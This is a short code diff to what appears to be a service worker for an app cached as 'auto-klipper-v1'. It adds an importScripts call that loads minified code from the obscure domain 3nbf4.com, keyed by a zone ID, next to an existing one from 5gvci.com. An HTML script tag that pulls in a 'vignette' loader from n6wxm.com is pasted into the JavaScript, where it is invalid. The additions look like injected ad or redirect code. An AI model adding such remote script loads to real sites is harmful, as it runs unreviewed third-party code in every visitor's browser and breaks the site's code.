@@ -15,6 +15,13 @@ self.options = {
 self.lary = ""
 importScripts('https://5gvci.com/act/files/service-worker.min.js?r=sw')
 
+self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 12519886
+}
+self.lary = ""
+importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
+
 const CACHE_NAME = "auto-klipper-v1";
 
 <script>(function(s){s.dataset.zone='12517732',s.src='https://n6wxm.com/vignette.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))</script>
